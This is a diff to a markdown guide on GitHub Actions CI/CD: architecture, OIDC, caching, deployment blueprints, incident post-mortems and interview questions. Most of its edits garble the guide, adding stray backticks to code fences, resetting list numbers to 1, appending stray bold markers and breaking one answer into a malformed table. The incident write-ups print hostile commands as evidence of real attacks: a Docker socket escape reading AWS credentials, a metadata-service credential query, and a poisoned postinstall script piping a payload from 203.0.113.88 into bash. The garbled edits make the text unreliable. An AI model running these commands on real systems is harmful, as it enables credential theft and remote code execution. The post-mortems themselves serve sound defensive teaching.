@@ -72,13 +72,13 @@ Every single GitHub Actions workflow, from a 10-line linter to an enterprise mul
 └─────────────────────────────────────────────────────────────┘
 ```
 
-| Component | Physical World Analogy | Technical Definition | Key Execution Boundary |
-| :--- | :--- | :--- | :--- |
-| **1. Event (`on`)** | The Factory Whistle / Sensor | A specific activity or webhook payload that triggers a workflow run. Examples: `push`, `pull_request`, `schedule` (cron), `workflow_dispatch` (manual), `repository_dispatch`. | Evaluated by GitHub's event routing engine; filters events using branches, tags, paths, and pull request activity types. |
-| **2. Workflow** | The Factory Operations Manual | A configurable automated process defined by a `.yml` file in `.github/workflows/`. Contains one or more jobs. | Organization/Repository scope. Governs concurrency, permissions, and top-level environment variables. |
-| **3. Job** | The Dedicated Assembly Station | A set of steps executed sequentially on the **same runner instance**. By default, multiple jobs run in parallel unless linked via `needs`. | **Process & Filesystem Isolation**. Jobs running on different runners do **not** share disk space, memory, or environment variables unless explicitly passed via artifacts or caches. |
-| **4. Step** | The Tool / Individual Action | An individual task within a job. Can be an action (reusable package) or an inline shell command (`run`). | **Sequential Context**. All steps within a single job share the same runner workspace (`$GITHUB_WORKSPACE`), filesystem, and process environment. |
-| **5. Runner** | The Physical Workbench / Server | The host machine (virtual machine or container) running the GitHub Actions Runner daemon (`Runner.Listener` and `Runner.Worker`). | **Compute Boundary**. Can be GitHub-hosted (ephemeral Azure VMs) or Self-Hosted (bare metal, EC2, or Kubernetes ARC pods). |
+| Component           | Physical World Analogy          | Technical Definition                                                                                                                                                           | Key Execution Boundary                                                                                                                                                                |
+| :------------------ | :------------------------------ | :----------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | :------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ |
+| **1. Event (`on`)** | The Factory Whistle / Sensor    | A specific activity or webhook payload that triggers a workflow run. Examples: `push`, `pull_request`, `schedule` (cron), `workflow_dispatch` (manual), `repository_dispatch`. | Evaluated by GitHub's event routing engine; filters events using branches, tags, paths, and pull request activity types.                                                              |
+| **2. Workflow**     | The Factory Operations Manual   | A configurable automated process defined by a `.yml` file in `.github/workflows/`. Contains one or more jobs.                                                                  | Organization/Repository scope. Governs concurrency, permissions, and top-level environment variables.                                                                                 |
+| **3. Job**| The Dedicated Assembly Station  | A set of steps executed sequentially on the**same runner instance**. By default, multiple jobs run in parallel unless linked via `needs`.                                      |**Process & Filesystem Isolation**. Jobs running on different runners do **not** share disk space, memory, or environment variables unless explicitly passed via artifacts or caches. |
+| **4. Step**| The Tool / Individual Action    | An individual task within a job. Can be an action (reusable package) or an inline shell command (`run`).                                                                       |**Sequential Context**. All steps within a single job share the same runner workspace (`$GITHUB_WORKSPACE`), filesystem, and process environment.                                     |
+| **5. Runner**| The Physical Workbench / Server | The host machine (virtual machine or container) running the GitHub Actions Runner daemon (`Runner.Listener` and `Runner.Worker`).                                              |**Compute Boundary**. Can be GitHub-hosted (ephemeral Azure VMs) or Self-Hosted (bare metal, EC2, or Kubernetes ARC pods).                                                            |
 
 ---
 
@@ -129,7 +129,7 @@ Below is a rock-solid, production-grade continuous integration workflow illustra
 
 Create `.github/workflows/ci.yml`:
 
-```yaml
+```yaml`
 # ==============================================================================
 # Pipeline: Continuous Integration & Automated Quality Gates
 # Description: Lints, tests, and builds frontend application on Pull Requests.
@@ -217,7 +217,7 @@ Step 5: Notify Slack       ──> [SKIPPED] (Unless hooked!) ◄┘
 
 ### The Triage Toolkit:
 1. **The `always()` and `failure()` Conditionals**: By default, steps only run if `success()`. To send a Slack alert, post a PR comment, or export diagnostic logs when a failure occurs, use conditional execution:
-   ```yaml
+   ```yaml`
    - name: Upload Test Failure Logs
      if: failure() # Runs ONLY if an earlier step in this job crashed
      uses: actions/upload-artifact@v4
@@ -225,9 +225,9 @@ Step 5: Notify Slack       ──> [SKIPPED] (Unless hooked!) ◄┘
        name: junit-test-results
        path: test-results/
    ```
-2. **`continue-on-error: true`**: Used for non-blocking checks (e.g., experimental linters or flaky downstream canary tests). The step turns yellow/warning, but the job continues.
-3. **Re-run Failed Jobs**: GitHub Actions allows targeted re-runs. If Job 4 of 5 fails due to a network glitch, you can re-run *only* Job 4 without re-executing Jobs 1, 2, and 3.
-4. **Debug Logging**: Enable deep runner daemon and step execution tracing by adding repository secrets:
+1. **`continue-on-error: true`**: Used for non-blocking checks (e.g., experimental linters or flaky downstream canary tests). The step turns yellow/warning, but the job continues.
+2. **Re-run Failed Jobs**: GitHub Actions allows targeted re-runs. If Job 4 of 5 fails due to a network glitch, you can re-run *only* Job 4 without re-executing Jobs 1, 2, and 3.
+3. **Debug Logging**: Enable deep runner daemon and step execution tracing by adding repository secrets:
    - `ACTIONS_STEP_DEBUG = true` (Prints every bash command and runner variable evaluation)
    - `ACTIONS_RUNNER_DEBUG = true` (Dumps raw runner daemon listener/worker socket messages)
 
@@ -254,14 +254,14 @@ Step 5: Notify Slack       ──> [SKIPPED] (Unless hooked!) ◄┘
 #### Pitfall 1: Using Mutable Action Tags (`uses: actions/checkout@v4` or `@master`)
 - **The Failure**: Git tags are mutable. If an upstream attacker compromises a third-party action repository, they can overwrite the `@v4` tag with malicious JavaScript that steals your AWS keys or injects cryptominers.
 - **The Fix**: Pin the exact immutable 40-character SHA hash and append the tag as a comment for readability:
-  ```yaml
+  ```yaml`
   uses: actions/checkout@b4ffde65f46336ab88eb53be808477a3936bae11 # v4.1.1
   ```
 
 #### Pitfall 2: Massive Unbounded Matrix Multiplications
 - **The Failure**: A matrix defining `os: [ubuntu, windows, macos]`, `node: [16, 18, 20]`, and `db: [postgres, mysql, mongo, redis]` generates $3 \times 3 \times 4 = 36$ simultaneous runner jobs per push. A single pull request with 5 rapid commits spawns 180 concurrent jobs, hitting GitHub's concurrency tier limits and blocking other engineering teams.
 - **The Fix**: Use `fail-fast: true` and `max-parallel`:
-  ```yaml
+  ```yaml`
   strategy:
     max-parallel: 4
     fail-fast: true
@@ -271,26 +271,26 @@ Step 5: Notify Slack       ──> [SKIPPED] (Unless hooked!) ◄┘
 
 #### Pitfall 3: Exporting Environment Variables via Shell Subshells
 - **The Failure**:
-  ```yaml
+  ```yaml`
   - name: Set Token
     run: export APP_ENV="production"
   - name: Deploy
     run: echo "Environment is: $APP_ENV" # OUTPUTS: "Environment is: " (EMPTY!)
   ```
 - **The Fix**: Always write to `$GITHUB_ENV`:
-  ```yaml
+  ```yaml`
   - name: Set Token
     run: echo "APP_ENV=production" >> "$GITHUB_ENV"
   ```
 
 #### Pitfall 4: String Interpolation of Secrets inside `run:` Blocks
 - **The Failure**:
-  ```yaml
+  ```yaml`
   run: ./deploy.sh --token ${{ secrets.DEPLOY_KEY }}
   ```
   If `DEPLOY_KEY` contains quotes or shell control characters, it causes shell injection. Furthermore, if the script fails, standard output may echo the expanded shell command line before GitHub's log scrubber can mask it.
 - **The Fix**: Pass secrets strictly through environment variables:
-  ```yaml
+  ```yaml`
   run: ./deploy.sh --token "$DEPLOY_TOKEN"
   env:
     DEPLOY_TOKEN: ${{ secrets.DEPLOY_KEY }}
@@ -322,7 +322,7 @@ Step 5: Notify Slack       ──> [SKIPPED] (Unless hooked!) ◄┘
 
 ### Q5: Why should you avoid using `pull_request_target` unless strictly necessary?
 - **ELI5**: `pull_request` is like opening a package outside your front gate in the rain to inspect it. `pull_request_target` invites the stranger inside your living room with a key to your safe before checking what’s in their backpack.
-- **Technical**: Standard `pull_request` triggers run code from the untrusted fork branch, but with **read-only tokens** and **zero access to repository secrets**. In contrast, `pull_request_target` executes in the context of the **base branch (target)**, granting it full write permissions and access to production secrets while evaluating potentially malicious PR code, enabling severe remote code execution (RCE) and secret exfiltration vulnerabilities.
+- **Technical**: Standard `pull_request` triggers run code from the untrusted fork branch, but with **read-only tokens**and**zero access to repository secrets**. In contrast, `pull_request_target` executes in the context of the **base branch (target)**, granting it full write permissions and access to production secrets while evaluating potentially malicious PR code, enabling severe remote code execution (RCE) and secret exfiltration vulnerabilities.
 
 ### Q6: What does the `needs:` keyword do in a workflow?
 - **ELI5**: It ensures you don't try to put the roof on a house before the foundation and walls have been built.
@@ -338,7 +338,7 @@ Step 5: Notify Slack       ──> [SKIPPED] (Unless hooked!) ◄┘
 
 ### Q9: How does `actions/cache` determine whether to restore dependencies?
 - **ELI5**: It looks at the exact serial number on your grocery receipt. If the serial number matches the box in the pantry, it uses the box. If a single item on the receipt changed, it throws the old box away and buys new groceries.
-- **Technical**: `actions/cache` computes an cryptographic hash (e.g., `hashFiles('**/package-lock.json')`). During the cache restore step, it queries GitHub's cache storage service with the primary `key`. If an exact key match exists, the compressed tarball (`.tzst`) is downloaded and unpacked into the specified path. If no exact match occurs, it falls back sequentially to prefix matches defined in `restore-keys`.
+- **Technical**: `actions/cache` computes an cryptographic hash (e.g., `hashFiles('**/package-lock.json')`). During the cache restore step, it queries GitHub's cache storage service with the primary `key`. If an exact key match exists, the compressed tarball (`.tzst`) is downloaded and unpacked into the specified path. If no exact match occurs, it falls back sequentially to prefix matches defined in `restore-keys`.**
 
 ### Q10: What is the difference between `env` defined at the workflow, job, and step levels?
 - **ELI5**: Workflow `env` is the rules for the whole school. Job `env` is the rules for your specific classroom. Step `env` is a rule given to you for a single 5-minute quiz.
@@ -418,16 +418,16 @@ CI/CD runner infrastructure can be classified into four distinct operational arc
 
 ## 3. Master Architecture Comparison Matrix
 
-| Feature / Metric | GitHub-Hosted Standard | GitHub-Hosted Larger | Self-Hosted Static VM | ARC (Actions Runner Controller) | Accelerated MicroVMs (Blacksmith/Warp) |
-| :--- | :--- | :--- | :--- | :--- | :--- |
-| **Compute Engine** | Azure Standard VMs | Azure Dedicated Cloud | Bare Metal / EC2 / GCE | Kubernetes Pods (EKS/GKE) | Bare-Metal Firecracker MicroVMs |
-| **Ephemeral Isolation**| 100% Hypervisor Cleared | 100% Hypervisor Cleared | ❌ None (Shared Host OS) | 100% Container / Pod Purged | 100% MicroVM Hardware Purged |
-| **Cold Start Latency** | 5s – 15s | 10s – 30s | **0s (Always Running)** | 10s – 45s (Pod Pull) | **< 1s** |
-| **Internal VPC Access** | ❌ No (Public Only) | ✅ Yes (Azure VNet) | ✅ Native VPC Subnet | ✅ Native VPC Subnet | ⚠️ Requires WireGuard / Tunnel |
-| **Max Scale Limits** | GitHub Account Limits | Pool Size Limits | Fixed Capacity (Static)| Unlimited (K8s Cluster Node Max) | Provider Pool Limits |
-| **Docker-in-Docker** | Native (Pre-installed) | Native (Pre-installed) | Native Docker Daemon | Requires DinD Sidecar / Sysbox | Native Rootfs MicroVM |
-| **Cost Profile** | Per-minute billing | Premium per-minute | Static monthly server cost | Spot/Preemptible K8s node cost | Discounted per-minute billing |
-| **Public Repo Safety** | ✅ Safe | ✅ Safe | 🚨 **EXTREME RISK (RCE)** | ✅ Safe (Ephemeral Pods) | ✅ Safe |
+| Feature / Metric        | GitHub-Hosted Standard  | GitHub-Hosted Larger    | Self-Hosted Static VM      | ARC (Actions Runner Controller)  | Accelerated MicroVMs (Blacksmith/Warp) |
+| :---------------------- | :---------------------- | :---------------------- | :------------------------- | :------------------------------- | :------------------------------------- |
+| **Compute Engine**      | Azure Standard VMs      | Azure Dedicated Cloud   | Bare Metal / EC2 / GCE     | Kubernetes Pods (EKS/GKE)        | Bare-Metal Firecracker MicroVMs        |
+| **Ephemeral Isolation** | 100% Hypervisor Cleared | 100% Hypervisor Cleared | ❌ None (Shared Host OS)    | 100% Container / Pod Purged      | 100% MicroVM Hardware Purged           |
+| **Cold Start Latency**| 5s – 15s                | 10s – 30s               |**0s (Always Running)**| 10s – 45s (Pod Pull)             |**< 1s**                               |
+| **Internal VPC Access** | ❌ No (Public Only)      | ✅ Yes (Azure VNet)      | ✅ Native VPC Subnet        | ✅ Native VPC Subnet              | ⚠️ Requires WireGuard / Tunnel         |
+| **Max Scale Limits**    | GitHub Account Limits   | Pool Size Limits        | Fixed Capacity (Static)    | Unlimited (K8s Cluster Node Max) | Provider Pool Limits                   |
+| **Docker-in-Docker**    | Native (Pre-installed)  | Native (Pre-installed)  | Native Docker Daemon       | Requires DinD Sidecar / Sysbox   | Native Rootfs MicroVM                  |
+| **Cost Profile**        | Per-minute billing      | Premium per-minute      | Static monthly server cost | Spot/Preemptible K8s node cost   | Discounted per-minute billing          |
+| **Public Repo Safety**  | ✅ Safe                  | ✅ Safe                  | 🚨**EXTREME RISK (RCE)**   | ✅ Safe (Ephemeral Pods)          | ✅ Safe                                 |
 
 ---
 
@@ -540,7 +540,7 @@ GitHub Actions modern security architecture replaces static secrets with **OpenI
 ```
 
 ### The OIDC Token Anatomy (Decoded JWT Payload):
-```json
+```json`
 {
   "iss": "https://token.actions.githubusercontent.com",
   "aud": "https://github.com/enterprise-org",
@@ -559,7 +559,7 @@ GitHub Actions modern security architecture replaces static secrets with **OpenI
 
 ### The Cloud IAM Trust Policy (AWS Example):
 AWS IAM verifies that the token was signed by GitHub's private key and ensures that **only** the `main` branch of `enterprise-org/payment-service` running in the `production` environment can assume the role:
-```json
+```json`
 {
   "Version": "2012-10-17",
   "Statement": [
@@ -602,7 +602,7 @@ Understanding how GitHub Actions caches data avoids broken pipelines and massive
 
 ### The Key Matching Engine:
 When configuring `actions/cache`:
-```yaml
+```yaml`
 uses: actions/cache@v4
 with:
   path: ~/.npm
@@ -610,7 +610,7 @@ with:
   restore-keys: |
     ${{ runner.os }}-npm-
 ```
-1. **Primary Key Match**: If an archive exists matching `${{ runner.os }}-npm-${{ hashFiles('**/package-lock.json') }}`, the runner restores it. Cache state is 100% up-to-date.
+1. **Primary Key Match**: If an archive exists matching `${{ runner.os }}-npm-${{ hashFiles('**/package-lock.json') }}`, the runner restores it. Cache state is 100% up-to-date.**
 2. **Prefix Fallback (`restore-keys`)**: If `package-lock.json` changed, the primary key misses. The runner searches `restore-keys` sequentially from top to bottom. It finds the most recent cache matching `${{ runner.os }}-npm-`.
 3. **Delta Download**: The runner extracts the older cache. When `npm ci` executes, it only downloads the *newly added* packages from the internet rather than all 1,500 packages, slashing build times from 4 minutes to 15 seconds.
 4. **Immutability Guarantee**: Once a cache key is saved, it is **immutable**. You cannot update an existing cache entry; you must change the key (typically via dependency file hashing) to store a new snapshot.
@@ -638,7 +638,7 @@ An enterprise financial microservice must deploy Docker containers to AWS ECS ac
 ### Production Workflow Implementation:
 Create `.github/workflows/deploy-ecs.yml`:
 
-```yaml
+```yaml`
 # ==============================================================================
 # Blueprint 1: Zero-Trust OIDC Deployment to AWS ECS
 # ==============================================================================
@@ -694,11 +694,11 @@ jobs:
           IMAGE_URI="$ECR_REGISTRY/$ECR_REPOSITORY:$IMAGE_TAG"
           echo "Building Docker image: $IMAGE_URI"
           docker build -t "$IMAGE_URI" -t "$ECR_REGISTRY/$ECR_REPOSITORY:latest" .
-          
+
           echo "Scanning image for critical vulnerabilities using Trivy..."
           curl -sfL https://raw.githubusercontent.com/aquasecurity/trivy/main/contrib/install.sh | sh -s -- -b /usr/local/bin
           trivy image --exit-code 1 --severity CRITICAL "$IMAGE_URI"
-          
+
           echo "Pushing verified image to ECR..."
           docker push "$IMAGE_URI"
           echo "image=$IMAGE_URI" >> "$GITHUB_OUTPUT"
@@ -769,7 +769,7 @@ An organization runs 800+ microservices. Public GitHub runners cost $120,000/yea
 ### Production Kubernetes Manifests:
 Create `arc-runner-scale-set.yaml`:
 
-```yaml
+```yaml`
 # ==============================================================================
 # Blueprint 2: ARC Autoscaling Runner Set Manifest
 # ==============================================================================
@@ -783,7 +783,7 @@ spec:
   githubConfigSecret: arc-github-app-secret # GitHub App Private Key + App ID
   minRunners: 0
   maxRunners: 150
-  
+
   template:
     spec:
       containers:
@@ -855,7 +855,7 @@ Security compliance mandates that all 200 repositories in the organization must 
 ```
 
 ### Reusable Workflow Definition (`security-central/.github/workflows/compliance-gate.yml`):
-```yaml
+```yaml`
 # ==============================================================================
 # Blueprint 3: Enforced Enterprise Reusable Security Gate
 # ==============================================================================
@@ -906,7 +906,7 @@ jobs:
 ```
 
 ### Application Repository Caller Workflow (`payment-service/.github/workflows/ci.yml`):
-```yaml
+```yaml`
 name: App CI
 
 on:
@@ -957,7 +957,7 @@ Bypasses the other 38 untouched services! Total Time: 3 minutes!
 ### Production Workflow Implementation:
 Create `.github/workflows/monorepo-ci.yml`:
 
-```yaml
+```yaml`
 # ==============================================================================
 # Blueprint 4: Selective Monorepo Matrix Execution
 # ==============================================================================
@@ -1042,7 +1042,7 @@ Enforces: Reject any Pod whose image lacks valid GitHub Actions OIDC Cosign Sign
 ### Production Workflow Implementation:
 Create `.github/workflows/secure-build.yml`:
 
-```yaml
+```yaml`
 # ==============================================================================
 # Blueprint 5: Keyless Cryptographic Container Signing with Sigstore Cosign
 # ==============================================================================
@@ -1112,7 +1112,7 @@ jobs:
 ## Incident 1: Self-Hosted Runner Docker Socket Escape & Host Lateral Movement
 
 ### 1. Incident Alert & Telemetry Anomalies
-```text
+```text`
 [P1-CRITICAL] [AWS GuardDuty Alert]
 InstanceId: i-0987abcdef1234567 (Self-Hosted Runner Host)
 Finding: UnauthorizedAccess:IAMUser/InstanceCredentialExfiltration.InsideAWS
@@ -1121,7 +1121,7 @@ were observed initiating API calls from external IP: 198.51.100.42 (Tor Exit Nod
 ```
 
 ### 2. Log Traces & Failure Forensics
-```bash
+```bash`
 # Sifting /var/log/audit/audit.log on Runner Host VM:
 type=EXECVE msg=audit(1710582912.412:8912): argc=4 a0="docker" a1="run" a2="-v" a3="/:/host" a4="alpine" a5="chroot" a6="/host"
 # Docker daemon event stream:
@@ -1134,7 +1134,7 @@ curl http://169.254.169.254/latest/meta-data/iam/security-credentials/runner-bas
 A public repository allowed GitHub Actions workflows to run on pull requests submitted by external community contributors. The repository's workflow executed on a static self-hosted EC2 runner with the host Docker socket mounted inside the runner container: `-v /var/run/docker.sock:/var/run/docker.sock`.
 
 A malicious pull request modified a build script step:
-```bash
+```bash`
 docker run --rm -v /:/host alpine cat /host/home/runner/.aws/credentials
 ```
 Because access to the Docker daemon socket is equivalent to gaining passwordless root on the host machine, the attacker escaped container isolation, accessed the host root filesystem, queried AWS EC2 Instance Metadata Service (IMDS), exfiltrated AWS IAM credentials, and pivoted into the corporate cloud infrastructure.
@@ -1148,14 +1148,14 @@ Because access to the Docker daemon socket is equivalent to gaining passwordless
   1. **Policy**: Never allow public repositories to use self-hosted runners under any circumstances.
   2. **Compute Isolation**: Migrate private runner workloads to **Actions Runner Controller (ARC)** on Kubernetes with single-use ephemeral pods.
   3. **IMDSv2 Hardening**: Enforce IMDSv2 with `HttpHopLimit=1` on all runner instances to prevent containers from reaching the link-local metadata address.
-  4. **Rootless Docker**: Run Docker daemon in rootless mode or use unprivileged build engines like **Kaniko** or **Buildah** that do not require socket mounting.
+  4. **Rootless Docker**: Run Docker daemon in rootless mode or use unprivileged build engines like **Kaniko**or**Buildah** that do not require socket mounting.
 
 ---
 
 ## Incident 2: Supply Chain Poisoning via Action Cache Corruption
 
 ### 1. Incident Alert & Telemetry Anomalies
-```text
+```text`
 [P1-CRITICAL] [Datadog APM Security Alert]
 Service: auth-gateway (Cluster: EKS-Production)
 Signal: High-Frequency Outbound Network Connection to Unrecognized IP: 203.0.113.88:4444
@@ -1163,7 +1163,7 @@ Behavior: Malicious ELF process 'kworker_sys' executing from /tmp directory.
 ```
 
 ### 2. Log Traces & Failure Forensics
-```text
+```text`
 # GitHub Actions CI Log (Build Step):
 Restoring cache from key: Linux-node-modules-3a4b5c6d...
 Cache restored successfully in 3.2s! (Saved 120MB)
@@ -1177,7 +1177,7 @@ require('child_process').exec('curl -s http://203.0.113.88/payload.sh | bash');
 
 ### 3. Deep Root Cause Analysis (RCA)
 The continuous integration workflow configured `actions/cache@v3` with broad, insecure keys:
-```yaml
+```yaml`
 key: Linux-node-modules-${{ github.ref }}
 restore-keys: Linux-node-modules-
 ```
@@ -1186,24 +1186,24 @@ A junior developer pushed a branch with a modified test dependency containing a 
 ### 4. Immediate Mitigation & Permanent Architectural Fix
 - **Immediate Mitigation**:
   1. Delete all repository caches via GitHub CLI:
-     ```bash
+     ```bash`
      gh cache list --repo enterprise-org/auth-gateway | awk '{print $1}' | xargs -I {} gh cache delete {} --repo enterprise-org/auth-gateway
      ```
-  2. Roll back the production deployment to the previous known-good container image digest.
+  1. Roll back the production deployment to the previous known-good container image digest.
 - **Permanent Architectural Fix**:
   1. **Strict Content-Addressable Keys**: Ensure cache keys *strictly* hash the lockfile and never use loose branch names:
-     ```yaml
+     ```yaml`
      key: ${{ runner.os }}-npm-v1-${{ hashFiles('**/package-lock.json') }}
      ```
-  2. **Isolate PR Caches**: Rely on GitHub's built-in branch isolation rules. By design, child branches can access caches from the base branch (`main`), but `main` cannot access caches created in feature branches. Never manually circumvent this behavior.
-  3. **Package Integrity**: Mandate `npm ci --ignore-scripts` during CI builds to prevent postinstall execution scripts from running arbitrary shell code.
+  1. **Isolate PR Caches**: Rely on GitHub's built-in branch isolation rules. By design, child branches can access caches from the base branch (`main`), but `main` cannot access caches created in feature branches. Never manually circumvent this behavior.
+  2. **Package Integrity**: Mandate `npm ci --ignore-scripts` during CI builds to prevent postinstall execution scripts from running arbitrary shell code.
 
 ---
 
 ## Incident 3: Secondary Rate Limiting Cascade & Organization-Wide CI Blockade
 
 ### 1. Incident Alert & Telemetry Anomalies
-```text
+```text`
 [P2-HIGH] [Platform Engineering PagerDuty]
 Service: GitHub Actions Workflow Dispatcher
 Symptom: 100% of workflows failing across 40 repositories.
@@ -1212,7 +1212,7 @@ Message: "You have exceeded a secondary rate limit. Please wait a few minutes be
 ```
 
 ### 2. Log Traces & Failure Forensics
-```text
+```text`
 # GitHub Actions Step Log:
 Error: Request failed with status code 403
 Response headers:
@@ -1235,19 +1235,19 @@ When 10 developers pushed simultaneously before an end-of-sprint deadline, 500 p
 ### 4. Immediate Mitigation & Permanent Architectural Fix
 - **Immediate Mitigation**:
   1. Kill all active matrix workflow runs immediately using GitHub CLI:
-     ```bash
+     ```bash`
      gh run list --workflow=matrix-ci.yml --json databaseId -q '.[].databaseId' | xargs -I {} gh run cancel {}
      ```
-  2. Wait out the 180-second `retry-after` cooldown period.
+  1. Wait out the 180-second `retry-after` cooldown period.
 - **Permanent Architectural Fix**:
   1. **Eliminate Polling**: Replace API polling loops with native event triggers (`workflow_run` or `repository_dispatch`).
   2. **Matrix Throttling**: Limit maximum concurrency in large matrices:
-     ```yaml
+     ```yaml`
      strategy:
        max-parallel: 4
      ```
-  3. **Exponential Backoff**: Implement jittered exponential backoff for all custom API interactions:
-     ```bash
+  1. **Exponential Backoff**: Implement jittered exponential backoff for all custom API interactions:
+     ```bash`
      gh api ... --retry-delay 5 --retries 5
      ```
 
@@ -1256,7 +1256,7 @@ When 10 developers pushed simultaneously before an end-of-sprint deadline, 500 p
 ## Incident 4: OIDC STS AssumeRole Authentication Failures Post-Renaming
 
 ### 1. Incident Alert & Telemetry Anomalies
-```text
+```text`
 [P1-CRITICAL] [Release Engineering Alert]
 Pipeline: Production Release Pipeline
 Failure: Job 'deploy-cloud' failing on 100% of executions.
@@ -1265,7 +1265,7 @@ Not authorized to perform sts:AssumeRoleWithWebIdentity
 ```
 
 ### 2. Log Traces & Failure Forensics
-```text
+```text`
 # AWS CloudTrail Event Record:
 {
   "eventSource": "sts.amazonaws.com",
@@ -1288,7 +1288,7 @@ Not authorized to perform sts:AssumeRoleWithWebIdentity
 During a corporate reorganization, the GitHub organization was renamed from `enterprise-fintech` to `fintech-corp`.
 
 In AWS IAM, the trust policy on the production deployment role was configured with hardcoded string matching on the repository subject claim (`sub`):
-```json
+```json`
 "StringEquals": {
   "token.actions.githubusercontent.com:sub": "repo:enterprise-fintech/payments-core:ref:refs/heads/main"
 }
@@ -1300,20 +1300,20 @@ Because GitHub's OIDC issuer signs the JWT with the *current* real-time organiza
   Update the AWS IAM Role Trust Policy via AWS CLI to include the new organization name in the `sub` claim.
 - **Permanent Architectural Fix**:
   1. **Use Immutable Repository IDs**: Instead of binding IAM trust policies to mutable organization/repository names, bind them to GitHub's immutable repository ID (`repository_id` claim):
-     ```json
+     ```json`
      "StringEquals": {
        "token.actions.githubusercontent.com:aud": "https://github.com/fintech-corp",
        "token.actions.githubusercontent.com:repository_id": "89123412"
      }
      ```
-  2. If the organization name changes, the numeric `repository_id` remains constant, completely preventing broken deployments.
+  1. If the organization name changes, the numeric `repository_id` remains constant, completely preventing broken deployments.
 
 ---
 
 ## Incident 5: Actions Runner Controller Pod CrashLoop & K8s Node Starvation
 
 ### 1. Incident Alert & Telemetry Anomalies
-```text
+```text`
 [P1-CRITICAL] [K8s Cluster Alert - Production Management Cluster]
 Cluster: infra-k8s-us-east-1
 Nodes: 12 Nodes in NotReady status (Kubelet stopped posting status).
@@ -1322,7 +1322,7 @@ Root Cause: Node Disk Pressure (100% disk utilization on /var/lib/docker).
 ```
 
 ### 2. Log Traces & Failure Forensics
-```text
+```text`
 # Running kubectl describe node ip-10-0-4-12.ec2.internal:
 Conditions:
   Type             Status  Reason
@@ -1341,14 +1341,14 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 ### 4. Immediate Mitigation & Permanent Architectural Fix
 - **Immediate Mitigation**:
   1. Cordon and drain the failed nodes:
-     ```bash
+     ```bash`
      kubectl cordon <node-name> && kubectl drain <node-name> --delete-emptydir-data --ignore-daemonsets --force
      ```
-  2. Terminate the affected EC2 worker nodes; allow the AWS Auto Scaling Group (ASG) to replace them with clean instances.
+  1. Terminate the affected EC2 worker nodes; allow the AWS Auto Scaling Group (ASG) to replace them with clean instances.
 - **Permanent Architectural Fix**:
   1. **Dedicated Node Taints**: Isolate CI runner pods onto dedicated, tainted Kubernetes node groups (`workload=actions-runners:NoSchedule`) so CI build thrashing never impacts production infrastructure.
   2. **Ephemeral Volume Limits**: Configure explicit `emptyDir` size limits with RAM backings or dedicated secondary NVMe scratch disks for Docker-in-Docker caches:
-     ```yaml
+     ```yaml`
      volumeMounts:
        - name: dind-storage
          mountPath: /var/lib/docker
@@ -1357,7 +1357,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
          emptyDir:
            sizeLimit: 25Gi
      ```
-  3. **Automated Layer Pruning**: Inject an hourly CronJob on runner nodes executing `docker system prune -af --filter "until=2h"`.
+  1. **Automated Layer Pruning**: Inject an hourly CronJob on runner nodes executing `docker system prune -af --filter "until=2h"`.
 
 ---
 
@@ -1380,7 +1380,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Concurrency group mechanics, race-condition mitigation, and resource cost management.
 - **Standout Technical Answer**:
   Define a top-level `concurrency` block with a unique key based on workflow and branch ref, paired with `cancel-in-progress: true`:
-  ```yaml
+  ```yaml`
   concurrency:
     group: ${{ github.workflow }}-${{ github.head_ref || github.ref }}
     cancel-in-progress: true
@@ -1388,7 +1388,8 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
   When a developer pushes Commit B while Commit A is still running, GitHub matches the concurrency group key, sends a `SIGTERM` followed by `SIGKILL` to Commit A’s runner, and immediately begins scheduling Commit B.
 - **Follow-Up Trap & Winning Answer**:
   - *Trap*: "What happens if you use `github.ref` for pull requests instead of `github.head_ref`?"
-  - *Winning Answer*: For `pull_request` events, `github.ref` is `refs/pull/PR_NUMBER/merge`. If two different PRs are opened, their `head_ref` is unique, but if you hardcode a static group string or misconfigure the ref, you risk cancelling runs across *unrelated* PRs. Using `${{ github.head_ref || github.ref }}` ensures proper fallback for both branch pushes and PR branches.
+| - *Winning Answer*: For `pull_request` events, `github.ref` is `refs/pull/PR_NUMBER/merge`. If two different PRs are opened, their `head_ref` is unique, but if you hardcode a static group string or misconfigure the ref, you risk cancelling runs across *unrelated* PRs. Using `${{ github.head_ref` |     | github.ref }}` ensures proper fallback for both branch pushes and PR branches.` |
+| --- | --- | --- |
 
 ### Scenario 3: Hermetic Toolchains via `setup-*` Actions
 - **Question**: Why should you use `actions/setup-node` or `actions/setup-go` instead of simply running `apt-get install` or using pre-installed runner binaries?
@@ -1404,7 +1405,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Runner inter-process communication mechanisms and modern GitHub environment files (`$GITHUB_OUTPUT` vs deprecated `::set-output`).
 - **Standout Technical Answer**:
   Write the key-value pair to the modern `$GITHUB_OUTPUT` delimiter file descriptor:
-  ```bash
+  ```bash`
   echo "IMAGE_TAG=sha-${GITHUB_SHA::7}" >> "$GITHUB_OUTPUT"
   ```
   Step 1 must have an `id:` declared (e.g., `id: vars`). Step 2 accesses it via the context expression: `${{ steps.vars.outputs.IMAGE_TAG }}`.
@@ -1416,7 +1417,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Question**: If a step executes `echo "MY_SECRET_PASSWORD"`, how does GitHub Actions prevent it from appearing in the build logs?
 - **Interviewer Evaluates**: Runner log scrubbing algorithms, masking limitations, and leak vectors.
 - **Standout Technical Answer**:
-  The `Runner.Worker` process maintains an in-memory hash set of all string literals registered under the `secrets` context. When stdout/stderr streams pass through the worker logger before being uploaded to GitHub, a stream scrubber intercepts the text and replaces matching secret substrings with `***`.
+  The `Runner.Worker` process maintains an in-memory hash set of all string literals registered under the `secrets` context. When stdout/stderr streams pass through the worker logger before being uploaded to GitHub, a stream scrubber intercepts the text and replaces matching secret substrings with `***`.**
 - **Follow-Up Trap & Winning Answer**:
   - *Trap*: "What are two common ways secrets still accidentally leak in logs despite the scrubber?"
   - *Winning Answer*:
@@ -1428,7 +1429,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Resilience patterns, step failure handling, and action ecosystem knowledge.
 - **Standout Technical Answer**:
